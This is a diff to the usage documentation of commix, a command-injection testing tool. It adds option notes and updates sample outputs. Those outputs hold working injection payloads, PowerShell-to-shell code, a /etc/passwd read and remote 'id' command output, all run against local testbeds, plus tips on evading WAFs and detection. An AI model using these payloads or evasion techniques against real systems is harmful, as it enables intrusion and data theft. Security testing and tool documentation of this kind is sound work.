@@ -256,6 +256,7 @@ Options:
     --skip-empty        Skip testing the parameter(s) with empty value(s).
     --skip-static       Skip testing the parameter(s) that do not appear to be
                         dynamic.
+    --titles            Compare pages based only on their titles.
     --text-only         Compare pages based only on their textual content.
     --disable-stats     Disable the statistical model for detecting the delay.
     --failed-tries=F..  Set a number of failed injection tries, in file-based
@@ -457,6 +458,7 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Skip parameters that do not appear to be dynamic](#skip-parameters-that-do-not-appear-to-be-dynamic)
   - [Compare pages by their content length](#compare-pages-by-their-content-length)
   - [Retrieve the boolean-based page's length without its body](#retrieve-the-boolean-based-pages-length-without-its-body)
+  - [Compare pages by their titles](#compare-pages-by-their-titles)
   - [Compare pages by their textual content](#compare-pages-by-their-textual-content)
   - [Disable the statistical model for detecting the delay](#disable-the-statistical-model-for-detecting-the-delay)
   - [Set max number of failed attempts](#set-max-number-of-failed-attempts)
@@ -623,6 +625,10 @@ This option allows you to load a previously saved session from a `.sqlite` file.
 > - Sessions are automatically saved in the `.output/` directory - unless a custom path is specified.
 > - Combine with `--output-dir` for streamlined session and result management.
 > - Use `--ignore-session` if you want to temporarily skip loading a session without deleting it.
+> - A run that reports findings it replayed rather than found says how old the file they came out of
+>   is, once that is a week or more. Nothing in such a run was sent to the target, so a finding
+>   stored before the application was patched still reads as one; `--flush-session` tests it again
+>   and `--ignore-session` leaves what is stored out of the run.
 > - A resumed finding replays the payload that was stored, so the values that payload was built
 >   around - the document root, the temporary directory, the interpreter and the delay - are the
 >   stored ones. Passing a different `--tmp-path`, `--interpreter` or `--time-sec` is reported rather
@@ -795,7 +801,10 @@ summary this run ends with is written out in full either way, since it is printe
 the line the truncation applies to:
 
 ```text
-File contents: 'root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin ... mysql:x:102:106:MySQL Server,,,:/nonexistent:/bin/false'
+File contents: 'root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+...
+mysql:x:102:106:MySQL Server,,,:/nonexistent:/bin/false'
 ```
 
 ### Store run results to a JSON file
@@ -1041,6 +1050,10 @@ This option enables automation by predefining responses to commix’s interactiv
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --answers="quit=N,follow=N"
 ```
 
+Under `--batch` it is also the one way to say yes to a question whose default is no. The
+results-based question about whitespace, for instance, is not even reached in a batch run unless it
+is answered by name: `--answers="preserve whitespace=y"`.
+
 **PoC (`-m targets.txt` with
 `--answers="the others=N,exploit=N"` so it matches this run's actual prompt wording):** the
 "Do you want to exploit this injection point?" question, whose bracketed default is `Y`, is
@@ -1173,19 +1186,19 @@ Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: DEV;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
+ * Payload: 127.0.0.1;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: DEV;VUR="$(echo HCYNZS)";if [ ${#VUR} -eq 6 ];then echo QWHKWV;fi;
+ * Payload: 127.0.0.1;VURP=$(echo HCYNZS);if [ ${#VURP} -eq 6 ];then echo QWHKWV;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: DEV;VUR=$(echo QDGNVH);VUR1=${#VUR};sleep $((5*(6==$VUR1)));
+ * Payload: 127.0.0.1;VURP=$(echo QDGNVH);VURP1=${#VURP};sleep $((5*(6==$VURP1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: DEV;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
+ * Payload: 127.0.0.1;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
 ```
 
 ### Reload target URL (on each request)
@@ -1552,11 +1565,11 @@ Parameter: referer (HTTP Header)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: https://google.com'\nZYP="$(echo CKPGIW)"\n[ ${#ZYP} -eq 6 ]\n'
+ * Payload: https://google.com'\nZYPV=$(echo CKPGIW)\n[ ${#ZYPV} -eq 6 ]\n'
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: https://google.com';ZYP=$(echo EYRSHP);ZYP1=${#ZYP};sleep $((5*(6==$ZYP1)));'
+ * Payload: https://google.com';ZYPV=$(echo EYRSHP);ZYPV1=${#ZYPV};sleep $((5*(6==$ZYPV1)));'
 
  * Technique: File-based
  * Type: Blind command injection
@@ -1595,11 +1608,11 @@ Parameter: user-agent (HTTP Header)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: Mozilla/5.0'\nLVZ="$(echo GTSAAF)"\n[ ${#LVZ} -eq 6 ]\n'
+ * Payload: Mozilla/5.0'\nLVZO=$(echo GTSAAF)\n[ ${#LVZO} -eq 6 ]\n'
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: Mozilla/5.0';LVZ=$(echo VVZFBG);LVZ1=${#LVZ};sleep $((5*(6==$LVZ1)));'
+ * Payload: Mozilla/5.0';LVZO=$(echo VVZFBG);LVZO1=${#LVZO};sleep $((5*(6==$LVZO1)));'
 
  * Technique: File-based
  * Type: Blind command injection
@@ -1617,6 +1630,7 @@ It helps evade basic security mechanisms and filtering rules that:
 - Serve different content or behavior depending on the perceived client
 
 > [!NOTE]
+> - The headers that go with a browser's `User-Agent` follow it: `Accept` is sent as a browser sends it, and an `Accept-Language` is added, in place of the catch-all `*/*` and the silence a scanner is recognised by. A browser's `User-Agent` over a scanner's `Accept` still reads as a scanner to anything weighing the headers as a set.
 > - Can be combined with `--header` or `--headers` for further customization of HTTP headers.
 > - Useful in stealth assessments or when bypassing naive WAFs and CDN edge filters.
 
@@ -1669,7 +1683,7 @@ Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: FUP;echo GWPKWP$((65+98))$(echo GWPKWP)GWPKWP;
+ * Payload: 127.0.0.1;echo GWPKWP$((65+98))$(echo GWPKWP)GWPKWP;
 ```
 
 ### Set the encoding a parameter's value is carried in
@@ -1759,11 +1773,11 @@ Parameter: addr (Cookie)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;NLZ="$(echo XIRYAB)";[ ${#NLZ} -eq 6 ];
+ * Payload: 127.0.0.1;NLZG=$(echo XIRYAB);[ ${#NLZG} -eq 6 ];
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;NLZ=$(echo QEWTAJ);NLZ1=${#NLZ};sleep $((5*(6==$NLZ1)));
+ * Payload: 127.0.0.1;NLZG=$(echo QEWTAJ);NLZG1=${#NLZG};sleep $((5*(6==$NLZG1)));
 
  * Technique: File-based
  * Type: Blind command injection
@@ -1820,6 +1834,9 @@ same way:
 Option: `--cookie-del=CDEL`
 
 This option allows you to specify a custom delimiter character to separate multiple cookies in the `Cookie` header. By default, cookies are split using the semicolon (`;`) character. However, in certain applications or testing environments - such as those using custom parsing logic or non-standard formatting - using an alternative delimiter (e.g., `|` or `,`) may be necessary to ensure proper recognition and injection of individual cookie values.This is particularly useful when working with intercepted or reconstructed HTTP traffic that deviates from conventional formatting, or when fuzzing cookie-based injection points.
+
+> [!NOTE]
+> - It is a single character. A longer value is refused on the command line, since it would split the header somewhere nothing asked it to and leave every cookie behind the first one reported as absent. Written as an escape (e.g. `"\n"`), it counts as the one character it stands for.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/stateful/cookie_del.php" --cookie="addr=127.0.0.1|lang=en" --cookie-del="|" --skip-urlencode --level=2
@@ -1883,15 +1900,15 @@ Parameter: x-forwarded-for (HTTP Header)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: 127.0.0.1\nIFQ="$(echo WTZVDK)"\n[ ${#IFQ} -eq 6 ]\n
+ * Payload: 127.0.0.1\nIFQI=$(echo WTZVDK)\n[ ${#IFQI} -eq 6 ]\n
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;IFQ=$(echo XFPOMS);IFQ1=${#IFQ};sleep $((5*(6==$IFQ1)));
+ * Payload: 127.0.0.1;IFQI=$(echo XFPOMS);IFQI1=${#IFQI};sleep $((5*(6==$IFQI1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;IFQ=$(echo CPXAZP >/tmp/ATPPBS.txt);IFQ=$(cat /tmp/ATPPBS.txt);IFQ1=${#IFQ};sleep $((5*(6==${IFQ1})));
+ * Payload: 127.0.0.1;IFQI=$(echo CPXAZP >/tmp/ATPPBS.txt);IFQI=$(cat /tmp/ATPPBS.txt);IFQI1=${#IFQI};sleep $((5*(6==${IFQI1})));
 ```
 
 ### Set extra HTTP headers (bulk)
@@ -1964,6 +1981,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 Option: `--tor-port=TOR_PORT`
 
 This option allows you to override the default port used for Tor connections. It is particularly useful when your Tor service is configured to listen on a non-standard or custom port, ensuring that commix can correctly connect and route traffic through the Tor network without connectivity issues.
+
+> [!NOTE]
+> - It takes a port number, between 0 and 65535, and requires the `--tor` switch - nothing else reads it.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --tor --tor-port=9050
@@ -2164,6 +2184,10 @@ Switch: `--ignore-proxy`
 
 This option ignores any system or environment proxy settings and connects directly to the target server. It ensures that commix bypasses all configured proxies, establishing a direct network connection.
 
+> [!NOTE]
+> - It cannot be combined with `--proxy` or with `--tor`, both of which set a proxy this switch
+>   would then discard. Either is refused before the run starts rather than left to cancel out.
+
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ignore-proxy
 ```
@@ -2272,6 +2296,7 @@ A target that logs out, locks an account or expires a token after so many odd-lo
 > [!NOTE]
 > - How often it is visited is set with `--safe-freq`.
 > - Where the safe request needs a body, use `--safe-post`; where it needs more than that, `--safe-req`.
+> - The visit carries what the session is held by - the cookie, the `User-Agent`, the referer - and none of what a test carries: no anti-CSRF token, no randomised parameters, and nothing an evasion turned on, so it is not the one request in the run that stands out.
 
 ```bash
 python commix.py \
@@ -2306,7 +2331,7 @@ Identified the following injection point(s) with a total of 8 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: SYM;echo TYOSXV$((91+75))$(echo TYOSXV)TYOSXV;
+ * Payload: 127.0.0.1;echo TYOSXV$((91+75))$(echo TYOSXV)TYOSXV;
 ```
 
 ### Set how often the safe URL is visited
@@ -2488,11 +2513,19 @@ It can be useful when dealing with:
 - Unresponsive or rate-limited targets: Fine-tune the timeout to balance scan reliability and speed.
 - Burp Suite or proxy delays: Accommodate additional processing time when routing through intercepting proxies.
 
+A wait of less than three seconds is raised to three, and the run says which value it used instead. Under that, a target that is merely slow cannot be told from one that is not answering at all, and what gets reported is a parameter that is not injectable for a reason that was never the target's. Above that floor the value is read as it was given, fractions included - `--timeout=7.5` waits seven and a half seconds.
+
 > [!NOTE]
 > - Short timeouts may cause false negatives on slow or heavily loaded servers. Adjust accordingly.
+> - A negative wait is refused rather than raised, since nothing can be read from it.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --timeout=10
+```
+
+**PoC:** a wait too short to believe an answer from is raised rather than refused, and named when it is:
+```text
+[08:42:20] [warning] The value of the '--timeout' option is too low to tell a slow target from one that is not answering, so '3' is used instead.
 ```
 
 ### Set number of retry failed connection attempts
@@ -2520,6 +2553,8 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 Option: `--delay=SECONDS`
 
 This option adds a specified delay in seconds, between each HTTP request sent during the scanning process. Introducing this delay slows down the testing pace, helping to reduce the risk of triggering rate-limiting mechanisms, Web Application Firewalls (WAFs), or other security mechanisms. By pacing requests more discreetly, this option helps evade automated defenses and makes the scan less likely to be detected or blocked.
+
+The value is read as it was given, fractions included - `--delay=0.4` paces the run at four tenths of a second. That is the pace itself, which is a different thing from the random variation added on top of it by [`--jitter`](https://github.com/commixproject/commix/wiki/Usage#add-random-variation-to-the-delay-between-requests).
 
 A delay set here is the pace the scan starts at, not the only one it keeps to. Where the target begins answering as though it has had enough - `429 Too Many Requests` and the other codes sent when a request is turned away - commix waits longer of its own accord, doubling what it waits up to eight seconds and saying so each time. Once the target answers normally again, the added wait is given back a second at a time, so a scan that provoked one burst does not stay slow for the rest of its run. This matters where a rate limit would otherwise be met with a parameter reported as not injectable, when the requests were simply being turned away.
 
@@ -2812,11 +2847,20 @@ This option allows you to retrieve and read files from the target system, which 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --file-read="/etc/passwd" 
 ```
 
-**PoC:** the whole file comes back as one quoted line, trimmed here to its start:
+**PoC:** the file comes back as it is on disk, trimmed here to its first lines:
 ```text
 [info] Fetching the contents of the file '/etc/passwd'.
-File contents: 'root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin bin:x:2:2:bin:/bin:/usr/sbin/nologin ...'
+File contents: 'root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+...'
 ```
+
+Where the whole answer arrives at once - the results-based and dynamic-code techniques - the file is
+asked for as base64, so nothing a page does to whitespace can reach it and what comes back matches
+the file byte for byte. A technique that reads a byte at a time reads it plainly instead, since
+base64 is a third longer and every one of those bytes is paid for; a file retrieved that way can
+come back with its runs of whitespace folded.
 
 ### Write arbitrary content to a target file
 Option: `--file-write=FILE`
@@ -3184,7 +3228,7 @@ Identified the following injection point(s) with a total of 87 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: YSR';echo IYJJIX$((15+16))$(echo IYJJIX)IYJJIX;'
+ * Payload: 127.0.0.1';echo IYJJIX$((15+16))$(echo IYJJIX)IYJJIX;'
 ```
 
 ### Prepend custom string (to all injection payloads)
@@ -3213,7 +3257,7 @@ Identified the following injection point(s) with a total of 93 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: QWH'\necho CMUYUJ$((27+21))$(echo CMUYUJ)CMUYUJ\n
+ * Payload: 127.0.0.1'\necho CMUYUJ$((27+21))$(echo CMUYUJ)CMUYUJ\n
 ```
 
 ### Use tamper scripts to modify payloads
@@ -3234,11 +3278,25 @@ Answering yes sends the techniques around again with `${IFS}` in place of each s
 
 A filtered `-` is offered the same way, as a question of its own: every numeric test commix writes leans on `-eq`/`-ne`, so where nothing is confirmed and `dashlesstest` has not already been applied, commix asks before going around again with its tests written without one.
 
+A filtered `$` is the third of these, and the one none of the others can be written around: every command substitution commix writes opens with it, the heuristic's own probe included, and so does the `${IFS}` the whitespace retry reaches for first. A backtick opens the same substitution and is a different character, so where the probe comes back empty commix asks before trying that way:
+
+```text
+Do you want commix to try again in case a dollar sign ('$') is being filtered (e.g. by using a tamper script that substitutes through backticks instead)? [Y/n] Y
+[info] POST parameter 'addr' appears to be injectable via results-based classic command injection technique.
+```
+
+It is not asked where the substitution is not the shell's to make - `cmd.exe` has no backtick, and an interpreter is handed a program rather than a shell line.
+
 > [!NOTE]
 > - Combinations that would corrupt each other's output are rejected up front, with a message naming both scripts.
 > - Single-quoted parts of a payload and shell keywords are left untouched, since rewriting either would stop the payload from running.
 > - Providing this option settles the matter wherever commix would otherwise reach for a script itself - a detected WAF/IPS, or a filter it could not get a payload past: it keeps to the scripts given here rather than adding any of its own on top.
 > - A whitespace character picked by a script (e.g. `${IFS}`) suits the operating system it was picked for, so with multiple targets the choice is made again for each one.
+> - The payload printed in the summary at the end is the one of record - the payload as it was
+>   built, before the scripts rewrote it. That is what the session stores and what a resumed
+>   run replays, since what a script writes belongs to the run it was loaded in: a variable
+>   name drawn at random this time is not the name the next run draws. To see what actually
+>   went on the wire, run with `-v` (verbosity 1 and above prints each payload as it is sent).
 > - A script reached for on its own belongs to the parameter it was reached for, and is dropped before the next one is tested - what got past one parameter's filter says nothing about the next, and a substitute carried over is one more thing the next filter may block.
 
 ```bash
@@ -3325,6 +3383,7 @@ Given on its own it covers every language that is supported - currently `php`, `
 > - A shell reads a command substitution the same way an evaluated language does, so a parameter that only reaches a shell can still answer a code injection payload. Where the parameter proves injectable and nothing identified an evaluation sink, commix says so and suggests re-running without the switch, which tells the two apart.
 > - `--technique="e"` selected this before the switch existed; it is no longer accepted, and this switch replaces it.
 > - Some [tamper scripts](https://github.com/commixproject/commix/wiki/Usage#available-tamper-scripts) apply to an evaluation sink alone, rewriting the function a payload calls rather than the command it runs - `phphexname`, `phpconcat` and `phpserverheaders` for `PHP`, `pyhexname` for `Python`. They are skipped where the sink is a shell.
+> - A sink evaluated by `preg_replace()`'s `e` modifier reads its replacement for backreferences before it evaluates anything, so a payload reaches it with every `\` it is written with already spent: a command written `printf '\141\142\143'` arrived as `printf '123'`. `phpregreplace` writes them so they arrive as themselves, and is only needed for that shape of sink.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/eval.php?user=test" --eval=php
@@ -3336,13 +3395,45 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/eval.php?use
 [info] GET parameter 'user' appears to be injectable via time-based blind code injection technique.
 ```
 
+The same sink reached through `preg_replace()`'s `e` modifier, where the pattern is the parameter
+carrying the modifier and the replacement is what gets evaluated:
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/preg_replace.php?replace=/.%2B/e&with=1" -p with --eval=php --tamper=phpregreplace
+```
+
+> [!NOTE]
+> - The sink replaces the whole of what it was given, so the payload stands in place of the
+>   parameter's own value rather than behind it, and the page a true answer returns is a page of
+>   its own rather than the one that value returns. The boolean-based check calibrates on the two
+>   answers themselves and reports the string it learned (`--string="<b></b>"`), which is what the
+>   next run can be told instead of learning it again.
+> - A tamper script is what this sink needs, and any tamper script at all moves the `PHP` payload
+>   onto the backtick operator, which the interpreter reads before the shell does. A `$`, a backtick
+>   or a backslash of the command's own is written for that reading, so the shell is handed the
+>   character either way - the same holds for `--eval=ruby`, whose own operator reads `#{...}` in
+>   the same place.
+
+**PoC (verified against `http://localhost:8080`):**
+```text
+Identified the following injection point(s) with a total of 206 HTTP(S) requests:
+Parameter: with (GET)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: print(`echo	HBWMAU`.`echo	$((92+90))`.`echo	HBWMAU`.`echo	HBWMAU`)
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell type: 'POSIX'
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
 `ruby` reaches the same shape of sink through Ruby's own `eval`:
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/ruby/eval.rb" --data="user=test" --eval=ruby --technique=r --os-cmd="id"
 ```
 
-**PoC (verified against `http://localhost:8083`):**
+**PoC (verified against `http://localhost:8080`):**
 ```text
 Identified the following injection point(s) with a total of 14 HTTP(S) requests:
 Parameter: user (POST)
@@ -3479,7 +3570,9 @@ Execution output: 'uid=0(root) gid=0(root) groups=0(root)'
 where `Invoke-Expression` is not how the grammar itself runs a command: that cmdlet reads a string as
 PowerShell's own syntax, not as a pass-through to whatever shell the target's default one is, so a
 command built for that shell (`cmd.exe`'s `for /f` loops, or a POSIX one's `$(...)`) is shelled out to
-directly instead (`cmd /c` on Windows, `/bin/sh -c` elsewhere). It is also the one language whose
+directly instead (`cmd /c` on Windows; elsewhere `/bin/sh` is started and handed the command on its
+input, its output read straight off the pipe - collected through `Out-String` instead, every line
+break came back rewritten and a carriage return of the output's own was lost). It is also the one language whose
 comparison operators are worded (`-eq`, `-ne`, ...) rather than symbolic (`==`, `!=`, ...), which the
 boolean-based, time-based and tempfile-based techniques now ask each grammar for by name rather than
 assuming:
@@ -3494,15 +3587,22 @@ confirmed by feeding commix's own generated strings straight into PowerShell 7, 
 from a full CLI run):
 
 ```text
-Boolean-based, condition true:  test'+$(if (((((/bin/sh -c 'echo TAG' 2>&1) | Out-String)).TrimEnd()).Length -eq 6) { '' } else { throw 'x' })+'
+Boolean-based, condition true:  test'+$(if ([System.Text.Encoding]::UTF8.GetByteCount(($($i=New-Object Diagnostics.ProcessStartInfo;$i.FileName='/bin/sh';$i.RedirectStandardInput=$true;$i.RedirectStandardOutput=$true;$i.UseShellExecute=$false;$p=[Diagnostics.Process]::Start($i);$p.StandardInput.Write('exec 2>&1;'+'echo TAG');$p.StandardInput.Close();$p.StandardOutput.ReadToEnd())).TrimEnd([char]10)) -eq 3) { '' } else { throw 'x' })+'
   -> Hello, test!
-Boolean-based, condition false: test'+$(if (((((/bin/sh -c 'echo TAG' 2>&1) | Out-String)).TrimEnd()).Length -eq 7) { '' } else { throw 'x' })+'
+Boolean-based, condition false: test'+$(if ([System.Text.Encoding]::UTF8.GetByteCount(($($i=New-Object Diagnostics.ProcessStartInfo;$i.FileName='/bin/sh';$i.RedirectStandardInput=$true;$i.RedirectStandardOutput=$true;$i.UseShellExecute=$false;$p=[Diagnostics.Process]::Start($i);$p.StandardInput.Write('exec 2>&1;'+'echo TAG');$p.StandardInput.Close();$p.StandardOutput.ReadToEnd())).TrimEnd([char]10)) -eq 4) { '' } else { throw 'x' })+'
   -> Exception: x
-Results-based, cmd_execution:   test'+((/bin/sh -c 'echo TAG' 2>&1) | Out-String)+((/bin/sh -c 'echo TAG' 2>&1) | Out-String)+((/bin/sh -c 'id' 2>&1) | Out-String)+((/bin/sh -c 'echo TAG' 2>&1) | Out-String)+((/bin/sh -c 'echo TAG' 2>&1) | Out-String)+'
-  -> Hello, TAG TAG uid=0(root) gid=0(root) groups=0(root) TAG TAG!
+Results-based, cmd_execution:   test'+$(...'exec 2>&1;'+'echo TAG'...)+$(...'echo TAG'...)+$(...'id'...)+$(...'echo TAG'...)+$(...'echo TAG'...)+'
+  -> Hello, testTAG
+     TAG
+     uid=0(root) gid=0(root) groups=0(root)
+     TAG
+     TAG
+     !
 ```
 
 > [!NOTE]
+> - Each `$(...)` in the results-based line is the same reader the boolean-based lines carry in full,
+>   abbreviated to the command it is handed. The answer keeps the output's own line breaks.
 > - `('+'` / `'+'`) is the boundary this closes a single-quoted context with - the same `'` prefix
 >   and suffix `--level=3` already brute-forces for every other language.
 > - Time-based delays through `Start-Sleep`, and stops the page (rather than exiting the whole
@@ -3527,11 +3627,11 @@ Identified the following injection point(s) with a total of 18 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: BLK;echo UYSJFQ$((49+83))$(echo UYSJFQ)UYSJFQ;
+ * Payload: 127.0.0.1;echo UYSJFQ$((49+83))$(echo UYSJFQ)UYSJFQ;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: BLK;KKJ="$(echo QHLEVK)";if [ ${#KKJ} -eq 6 ];then echo KHOBAM;fi;
+ * Payload: 127.0.0.1;KKJI=$(echo QHLEVK);if [ ${#KKJI} -eq 6 ];then echo KHOBAM;fi;
 ```
 
 ### Select or skip the boundaries a technique is tried with
@@ -3568,7 +3668,7 @@ Identified the following injection point(s) with a total of 7 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: DDS;echo DJTSZR$((45+10))$(echo DJTSZR)DJTSZR;
+ * Payload: 127.0.0.1;echo DJTSZR$((45+10))$(echo DJTSZR)DJTSZR;
 ```
 `--test-skip="%0a"` still finds it, since the semicolon boundary it fell back on was never excluded:
 ```text
@@ -3576,7 +3676,7 @@ Identified the following injection point(s) with a total of 7 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: ZSM;echo TDXGFO$((2+14))$(echo TDXGFO)TDXGFO;
+ * Payload: 127.0.0.1;echo TDXGFO$((2+14))$(echo TDXGFO)TDXGFO;
 ```
 
 To narrow both at once, use each option for what it is for:
@@ -3591,7 +3691,7 @@ Identified the following injection point(s) with a total of 44 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: VPW|[ 6 -ne $(printf '%s' "EZXFUZ" | wc -c) ]||sleep 5|:
+ * Payload: 127.0.0.1|[ 6 -ne $(printf '%s' "EZXFUZ" | wc -c) ]||sleep 5|:
 ```
 
 **When this is worth reaching for.** Where the shape of a request is constrained by something other than the target: a proxy in front of the application that rejects a newline, a value that ends up somewhere a semicolon cannot travel, or a boundary already known to work that is worth going straight back to. It also cuts the number of requests a run spends, which matters against a target being tested gently.
@@ -3625,7 +3725,7 @@ Identified the following injection point(s) with a total of 45 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: LFP;VHT=$(echo VQUXEX);VHT1=${#VHT};sleep $((5*(6==$VHT1)));
+ * Payload: 127.0.0.1;VHTE=$(echo VQUXEX);VHTE1=${#VHTE};sleep $((5*(6==$VHTE1)));
 ```
 
 
@@ -3644,7 +3744,7 @@ This option specifies the time delay used in timing delay injection payloads to 
 > - The default is `0`, which means the delay is derived from the target rather than fixed: it is raised to a minimum safe delay based on the target's own measured response time, and auto-increased further if the responses turn out to be inconsistent.
 > - A value you set is treated as a floor, not an override. If it is below the minimum safe delay, the safe delay is used instead and a `debug` line reports the value actually in force.
 > - Before the first timing comparison, a baseline of clean response times is sampled so that a delay is judged against the target's normal latency rather than a fixed threshold.
-> - The payloads count the delay in whole seconds, so a fractional value (e.g. `2.5`) is rounded and the value actually used is reported.
+> - The payloads count the delay in whole seconds, so the option takes a whole number: a fractional value (e.g. `2.5`) is refused on the command line rather than adjusted.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --time-sec=5
@@ -3657,19 +3757,19 @@ Identified the following injection point(s) with a total of 64 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: CNE;echo NTATIN$((56+4))$(echo NTATIN)NTATIN;
+ * Payload: 127.0.0.1;echo NTATIN$((56+4))$(echo NTATIN)NTATIN;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: CNE;KVZ="$(echo TCNXDG)";if [ ${#KVZ} -eq 6 ];then echo UVKESD;fi;
+ * Payload: 127.0.0.1;KVZN=$(echo TCNXDG);if [ ${#KVZN} -eq 6 ];then echo UVKESD;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: CNE|[ 6 -ne $(printf '%s' "USUTRU" | wc -c) ]||sleep 5.0|:
+ * Payload: 127.0.0.1;KVZN=$(echo USUTRU);KVZN1=${#KVZN};sleep $((5*(6==$KVZN1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: CNE|echo PKKEKZ >/var/www/html/PKKEKZ.txt|:
+ * Payload: 127.0.0.1;echo PKKEKZ >/var/www/html/PKKEKZ.txt;
 ```
 
 ### Set web server temporary directory path for file uploads
@@ -3691,19 +3791,19 @@ Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: YJH;echo PODAQH$((15+43))$(echo PODAQH)PODAQH;
+ * Payload: 127.0.0.1;echo PODAQH$((15+43))$(echo PODAQH)PODAQH;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: YJH;RRT="$(echo UMCGTP)";if [ ${#RRT} -eq 6 ];then echo HEOUUJ;fi;
+ * Payload: 127.0.0.1;RRTK=$(echo UMCGTP);if [ ${#RRTK} -eq 6 ];then echo HEOUUJ;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: YJH;RRT=$(echo ACMFKN);RRT1=${#RRT};sleep $((5*(6==$RRT1)));
+ * Payload: 127.0.0.1;RRTK=$(echo ACMFKN);RRTK1=${#RRTK};sleep $((5*(6==$RRTK1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: YJH;echo RLVLOO >/var/www/html/RLVLOO.txt;
+ * Payload: 127.0.0.1;echo RLVLOO >/var/www/html/RLVLOO.txt;
 ```
 
 ### Set web server document root directory for file operations
@@ -3814,21 +3914,21 @@ Identified the following injection point(s) with a total of 64 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: WSX;python3 -c "print('BYHVRN'+str(int(24+86))+'BYHVRN'+'BYHVRN')";
+ * Payload: 127.0.0.1;python3 -c "print('BYHVRN'+str(int(24+86))+'BYHVRN'+'BYHVRN')";
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: WSX;UPO="$(echo MHTPIH)";if [ ${#UPO} -eq 6 ];then echo UIFBMX;fi;
+ * Payload: 127.0.0.1;UPOG=$(echo MHTPIH);if [ ${#UPOG} -eq 6 ];then echo UIFBMX;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: WSX|[ 6 -ne $(python3 -c "print(len('SWRDZG'))") ] ||$(python3 -c "import time
+ * Payload: 127.0.0.1|[ 6 -ne $(python3 -c "print(len('SWRDZG'))") ] ||$(python3 -c "import time
 time.sleep(0)") |$(python3 -c "import time
 time.sleep(5)")|:
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: WSX|$(python3 -c "f=open('/var/www/html/FXNAQR.txt','w')
+ * Payload: 127.0.0.1|$(python3 -c "f=open('/var/www/html/FXNAQR.txt','w')
 f.write('FXNAQR')
